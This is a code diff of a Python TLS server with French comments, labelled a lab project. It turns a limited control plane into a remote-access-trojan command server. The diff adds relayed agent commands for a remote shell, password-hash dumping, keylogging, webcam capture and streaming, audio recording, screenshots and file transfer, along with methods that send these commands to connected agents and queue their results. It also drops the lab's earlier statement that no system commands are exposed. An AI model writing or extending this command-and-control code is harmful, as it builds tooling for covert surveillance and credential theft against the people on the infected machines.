@@ -7,8 +7,11 @@ Le serveur :
   * route les messages via :func:`_route`, une fonction **pure** (pas d'I/O
     réseau) donc facilement testable.
 
-Conformément au périmètre du lab, seules des commandes du plan de contrôle sont
-exposées (``help``/``info``) : aucune exécution de commande système.
+Conformément au périmètre du lab, le serveur ne exécute jamais de commande
+système : les commandes locales du plan de contrôle (``help``/``info``) sont
+traitées directement, les commandes d'agent (``shell``, ``screenshot``, …) sont
+relayées vers le client, qui les exécute localement et renvoie le résultat
+(``RESULT``) au serveur.
 """
 
 from __future__ import annotations
@@ -17,13 +20,14 @@ import hmac
 import socket
 import ssl
 import threading
+from typing import Any
 
 from shared.audit import AuditLogger
 from shared.configuration import Config
 from shared.exceptions import FrameTooLargeError, IncompleteFrameError, ProtocolError
 from shared.files import FileReceiver, FileTransferError
 from shared.logging_setup import setup_logging
-from shared.messages import Message, MessageType, make_error, make_response
+from shared.messages import Message, MessageType, make_error, make_request, make_response
 from shared.protocol import PROTOCOL_VERSION, recv_frame, send_frame
 from server.session import Session, SessionManager
 from server.throttle import LoginThrottle
@@ -36,12 +40,40 @@ ERR_UNEXPECTED_TYPE = "ERR_UNEXPECTED_TYPE"
 ERR_NO_TRANSFER = "ERR_NO_TRANSFER"
 ERR_SERVER_BUSY = "ERR_SERVER_BUSY"
 ERR_AUTH_LOCKED = "ERR_AUTH_LOCKED"
+ERR_AGENT_COMMAND = "ERR_AGENT_COMMAND"
 
-# Commandes du plan de contrôle autorisées (jamais de commande système).
-ALLOWED_COMMANDS = ("help", "info")
+# Commandes du plan de contrôle autorisées. Le serveur n'exécute jamais de
+# commande système : les commandes locales (``help``/``info``) sont traitées
+# directement, les autres sont relayées vers l'agent qui les exécute.
+ALLOWED_COMMANDS = (
+    "help",
+    "info",
+    "download",
+    "upload",
+    "shell",
+    "ipconfig",
+    "screenshot",
+    "search",
+    "hashdump",
+    "keylogger",
+    "webcam_snapshot",
+    "webcam_stream",
+    "record_audio",
+)
+
+# Commandes traitées directement par le serveur (les autres sont relayées agent).
+LOCAL_COMMANDS = ("help", "info")
 
 # Messages de transfert de fichiers : traités hors _route (ils impliquent une I/O disque).
-_FILE_MESSAGE_TYPES = (MessageType.FILE_OFFER, MessageType.FILE_CHUNK, MessageType.FILE_DONE)
+# FILE_ACK est inclus : pendant un upload (serveur→agent) l'agent renvoie FILE_ACK
+# comme acquittement de chaque offre/chunk, tandis que en download (agent→serveur)
+# l'agent n'envoie jamais de FILE_ACK (il envoie OFFER/CHUNK/DONE).
+_FILE_MESSAGE_TYPES = (
+    MessageType.FILE_OFFER,
+    MessageType.FILE_CHUNK,
+    MessageType.FILE_DONE,
+    MessageType.FILE_ACK,
+)
 
 
 def build_tls_context(config: Config) -> ssl.SSLContext:
@@ -64,7 +96,7 @@ def _run_control_command(command: str, session: Session, config: Config) -> dict
     if command == "help":
         return {
             "commands": list(ALLOWED_COMMANDS),
-            "description": "plan de contrôle du lab — aucune commande système n'est exposée",
+            "description": "plan de contrôle : les commandes locales sont traitées par le serveur, les autres par l'agent",
         }
     # command == "info"
     return {
@@ -129,11 +161,20 @@ def _route(msg: Message, session: Session, config: Config) -> Message:
                 message=f"commande non autorisée: {command!r}",
                 session_id=sid,
             )
-        return make_response(
-            MessageType.RESULT,
+        if command in LOCAL_COMMANDS:
+            return make_response(
+                MessageType.RESULT,
+                in_reply_to=rid,
+                session_id=sid,
+                payload=_run_control_command(command, session, config),
+            )
+        # Les commandes d'agent sont émises par le serveur vers le client : un
+        # client qui les envoie lui-même émet un message malformé.
+        return make_error(
             in_reply_to=rid,
+            code=ERR_AGENT_COMMAND,
+            message=f"commande à exécuter côté agent, non supportée côté serveur: {command!r}",
             session_id=sid,
-            payload=_run_control_command(command, session, config),
         )
 
     if msg.type is MessageType.BYE:
@@ -243,7 +284,7 @@ class TLSServer:
         # En régime établi, la socket expire après `idle_timeout` d'inactivité :
         # une session silencieuse est fermée au lieu de retenir son thread.
         conn.settimeout(self.config.idle_timeout)
-        session = self.sessions.create(addr, max_sessions=self.config.max_sessions)
+        session = self.sessions.create(addr, socket=conn, max_sessions=self.config.max_sessions)
         if session is None:
             self.log.warning(
                 "connexion %s refusée : plafond de sessions atteint (%s)",
@@ -271,9 +312,15 @@ class TLSServer:
             self.log.info("session %s fermée", session.session_id)
             self.audit.session_closed(session, reason=session.metadata.get("close_reason", "normal"))
 
-    def _send(self, conn: socket.socket, message: Message) -> None:
+    def _send(self, conn: socket.socket, message: Message, *, session: Session | None = None) -> None:
+        """Envoie une trame (sécrialisée par le verrou d'écriture de la session s'il y a)."""
+        lock = session._write_lock if session is not None else None
         try:
-            send_frame(conn, message.to_json_bytes(), max_size=self.config.max_frame_size)
+            if lock is not None:
+                with lock:
+                    send_frame(conn, message.to_json_bytes(), max_size=self.config.max_frame_size)
+            else:
+                send_frame(conn, message.to_json_bytes(), max_size=self.config.max_frame_size)
         except OSError:
             pass
 
@@ -341,6 +388,78 @@ class TLSServer:
             session.incoming_file = None
             return make_error(in_reply_to=rid, code=exc.code, message=str(exc), session_id=sid)
 
+    def _handle_upload_ack(self, msg: Message, session: Session) -> Message:
+        """Traite un acquittement d'upload (fichier serveur -> agent).
+
+        Pendant un upload, l'agent renvoie FILE_ACK (après l'offre et chaque
+        chunk) et FILE_DONE (à la fin). Ces messages sont mis dans la file de la
+        session (consommée par la console opérateur) et un accusé est renvoyé à
+        l'agent pour clore chaque échange. Le FILE_DONE sort du mode upload.
+        """
+        if msg.type is MessageType.FILE_DONE:
+            session.uploading = False
+        session.result_queue.put(msg)
+        return make_response(
+            MessageType.FILE_ACK, in_reply_to=msg.request_id, session_id=session.session_id, payload={}
+        )
+
+    def start_file_upload(self, session_id: str) -> bool:
+        """Met la session en mode upload (transfert fichier serveur -> agent).
+
+        Pendant ce mode, les messages FILE_* reçus de l'agent sont traités comme
+        des acquittements (voir :meth:`_handle_upload_ack`) et non plus comme un
+        transfert destiné au serveur.
+        """
+        session = self.sessions.get(session_id)
+        if session is None:
+            return False
+        session.uploading = True
+        return True
+
+    def _handle_result(self, msg: Message, session: Session) -> Message:
+        """Traite un RESULT renvoyé par l'agent après une commande.
+
+        Le résultat est mis dans la file de la session (consommé par la console
+        opérateur via ``Session.get_result``) et un accusé est renvoyé à l'agent
+        pour clore l'échange. L'authentification est exigée : seul un agent qui
+        a reçu une commande du serveur peut renvoyer un résultat.
+        """
+        if not session.authenticated:
+            return make_error(
+                in_reply_to=msg.request_id,
+                code=ERR_UNAUTHENTICATED,
+                message="authentification requise",
+                session_id=session.session_id,
+            )
+        session.result_queue.put(msg)
+        return make_response(
+            MessageType.RESULT, in_reply_to=msg.request_id, session_id=session.session_id, payload={}
+        )
+
+    def send_command_to_session(
+        self, session_id: str, command: str, data: dict[str, Any] | None = None
+    ) -> Message | None:
+        """Envoie une COMMAND à l'agent de la session et retourne le message envoyé.
+
+        ``data`` est la charge utile supplémentaire du payload (par exemple
+        ``{"args": ["ls"]}``). Retourne ``None`` si la session est inconnue ou si
+        son socket est indisponible. Le résultat de l'agent sera disponible via
+        ``Session.get_result``.
+        """
+        session = self.sessions.get(session_id)
+        if session is None or session.socket is None:
+            return None
+        msg = make_request(
+            MessageType.COMMAND,
+            {"command": command, **(data or {})},
+            session_id=session.session_id,
+        )
+        if not session.write(msg):
+            self.log.warning("échec de l'envoi de la commande %s vers %s", command, session.session_id)
+            return None
+        self.audit.command(session, command, allowed=True)
+        return msg
+
     def _serve_session(self, conn: socket.socket, session: Session) -> None:
         while not self._stop.is_set():
             try:
@@ -356,7 +475,7 @@ class TLSServer:
                 session.metadata["close_reason"] = "idle_timeout"
                 break
             except FrameTooLargeError as exc:
-                self._send(conn, make_error(in_reply_to="", code=exc.code, message=str(exc)))
+                self._send(conn, make_error(in_reply_to="", code=exc.code, message=str(exc)), session=session)
                 break
             except OSError:
                 break
@@ -364,18 +483,23 @@ class TLSServer:
             try:
                 msg = Message.from_json_bytes(raw_frame)
             except ProtocolError as exc:
-                self._send(conn, make_error(in_reply_to="", code=exc.code, message=str(exc)))
+                self._send(conn, make_error(in_reply_to="", code=exc.code, message=str(exc)), session=session)
                 continue
 
             session.touch()
             if msg.type in _FILE_MESSAGE_TYPES:
-                response = self._handle_file_message(msg, session)
+                if session.uploading:
+                    response = self._handle_upload_ack(msg, session)
+                else:
+                    response = self._handle_file_message(msg, session)
             elif msg.type is MessageType.AUTH:
                 response = self._route_auth(msg, session)
+            elif msg.type is MessageType.RESULT:
+                response = self._handle_result(msg, session)
             else:
                 response = _route(msg, session, self.config)
             self._audit_message(msg, response, session)
-            self._send(conn, response)
+            self._send(conn, response, session=session)
             if msg.type is MessageType.BYE:
                 break
 
